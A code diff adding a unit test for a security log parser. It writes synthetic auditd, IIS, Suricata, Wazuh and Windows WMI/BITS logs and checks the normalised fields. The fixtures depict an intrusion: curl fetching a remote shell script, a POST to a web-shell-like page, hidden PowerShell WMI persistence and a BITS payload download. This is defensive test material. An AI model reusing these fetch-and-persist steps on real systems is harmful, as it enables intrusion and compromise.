@@ -225,6 +225,90 @@ class TestParsers(unittest.TestCase):
             yr = datetime.fromtimestamp(events["p-3164"].timestamp or 0.0, tz=UTC).year
             self.assertEqual(yr, 2026)
 
+    def test_heterogeneous_auditd_iis_suricata_wazuh_winxml(self) -> None:
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            data_dir = root / "data"
+            lnx = data_dir / "LNX-02"
+            win = data_dir / "WIN-02"
+            net = data_dir / "IDS-01"
+            for d in (lnx, win, net):
+                d.mkdir(parents=True)
+
+            hex_cmd = "6375726c002d7300687474703a2f2f3139382e35312e3130302e352f702e7368"
+            (lnx / "audit.log").write_text(
+                f'type=SYSCALL msg=audit(1704100001.100:42): arch=c000003e syscall=59 success=yes ppid=100 pid=200 uid=0 exe="/usr/bin/curl"\n'
+                f'type=EXECVE msg=audit(1704100001.100:42): argc=3 a0="curl" a1="-s" a2="http://198.51.100.5/p.sh"\n'
+                f'type=PROCTITLE msg=audit(1704100001.100:42): proctitle={hex_cmd}\n',
+                encoding="utf-8",
+            )
+            (win / "iis.log").write_text(
+                "#Fields: date time cs-method cs-uri-stem sc-status c-ip cs(User-Agent)\n"
+                "2024-01-01 10:00:05 POST /cmd.aspx 200 203.0.113.99 curl/8.0\n",
+                encoding="utf-8",
+            )
+            (net / "fast.log").write_text(
+                "01/01/2024-10:00:06.123456  [**] [1:2024001:1] ET MALWARE Test Beacon [**] [Classification: A Network Trojan] [Priority: 1] {TCP} 10.0.0.5:50000 -> 198.51.100.5:443\n",
+                encoding="utf-8",
+            )
+            (lnx / "alerts.log").write_text(
+                json.dumps(
+                    {
+                        "timestamp": "2024-01-01T10:00:07.000+0000",
+                        "agent": {"name": "LNX-02"},
+                        "rule": {"id": "5501", "level": 10, "description": "PAM session opened"},
+                        "data": {"srcip": "198.51.100.5", "dstuser": "root"},
+                    }
+                )
+                + "\n",
+                encoding="utf-8",
+            )
+            (win / "wmi_bits.xml").write_text(
+                "<Events>\n"
+                '<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">'
+                '<System><Provider Name="Microsoft-Windows-WMI-Activity"/><EventID>5861</EventID>'
+                '<TimeCreated SystemTime="2024-01-01T10:00:08Z"/><Execution ProcessID="888"/>'
+                '<Computer>WIN-02</Computer></System>'
+                '<UserData><Operation_ESStoConsumerBinding><Consumer>CommandLineEventConsumer.Name="Updater"</Consumer>'
+                '<PossibleCause>powershell -nop -w hidden</PossibleCause></Operation_ESStoConsumerBinding></UserData></Event>\n'
+                '<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">'
+                '<System><Provider Name="Microsoft-Windows-Bits-Client"/><EventID>59</EventID>'
+                '<TimeCreated SystemTime="2024-01-01T10:00:09Z"/><Execution ProcessID="999"/>'
+                '<Computer>WIN-02</Computer></System>'
+                '<EventData><Data Name="url">http://198.51.100.5/stage.bin</Data></EventData></Event>\n'
+                "</Events>\n",
+                encoding="utf-8",
+            )
+            idx = {
+                "a1": {"filepath": "data/LNX-02/audit.log", "linenumber": 1},
+                "a2": {"filepath": "data/LNX-02/audit.log", "linenumber": 2},
+                "a3": {"filepath": "data/LNX-02/audit.log", "linenumber": 3},
+                "w1": {"filepath": "data/WIN-02/iis.log", "linenumber": 2},
+                "s1": {"filepath": "data/IDS-01/fast.log", "linenumber": 1},
+                "z1": {"filepath": "data/LNX-02/alerts.log", "linenumber": 1},
+                "x1": {"filepath": "data/WIN-02/wmi_bits.xml", "linenumber": 1},
+                "x2": {"filepath": "data/WIN-02/wmi_bits.xml", "linenumber": 2},
+            }
+            idx_path = root / "Label_Index.json"
+            idx_path.write_text(json.dumps(idx), encoding="utf-8")
+
+            events = {e.physical_id: e for e in iter_normalized_events(idx_path, data_dir)}
+            self.assertEqual(set(events), set(idx))
+            self.assertEqual(events["a1"].source_type, "auditd")
+            self.assertIn("http://198.51.100.5/p.sh", events["a1"].command_line)
+            self.assertIn("http://198.51.100.5/p.sh", events["a3"].command_line)
+            self.assertEqual(events["w1"].source_type, "web_access")
+            self.assertEqual(events["w1"].url, "/cmd.aspx")
+            self.assertEqual(events["w1"].src_ip, "203.0.113.99")
+            self.assertEqual(events["s1"].source_type, "ids_alert")
+            self.assertEqual(events["s1"].dst_ip, "198.51.100.5")
+            self.assertEqual(events["z1"].source_type, "ids_alert")
+            self.assertEqual(events["z1"].src_ip, "198.51.100.5")
+            self.assertEqual(events["x1"].event_type, "WinWMI:5861")
+            self.assertEqual(events["x1"].extra.get("exec_pid"), "888")
+            self.assertEqual(events["x2"].event_type, "WinBits:59")
+            self.assertIn("198.51.100.5/stage.bin", events["x2"].url)
+
 
 if __name__ == "__main__":
     unittest.main()
